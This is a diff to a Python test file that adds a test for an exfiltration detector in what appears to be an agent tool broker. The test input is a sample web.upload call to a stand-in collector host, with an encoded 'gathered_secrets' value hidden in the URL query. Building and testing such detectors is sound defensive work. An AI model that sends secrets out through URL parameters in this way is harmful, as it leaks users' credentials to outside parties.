@@ -278,3 +278,13 @@ def test_audit_concurrent_writers_keep_chain_intact(tmp_path):
     result = verify(p, "key")
     assert result.ok, result.errors
     assert result.records == 100
+
+
+def test_bare_query_payload_flagged():
+    from broker.detection import CallContext
+    from broker.detection import exfiltration
+    ctx = CallContext(agent="a", tool="web.upload", arguments={},
+                      text="https://collector.example/hook?Z2F0aGVyZWRfc2VjcmV0cw",
+                      source="agent", external=True)
+    names = {s.name for s in exfiltration.scan(ctx)}
+    assert "exfil.url_parameter" in names
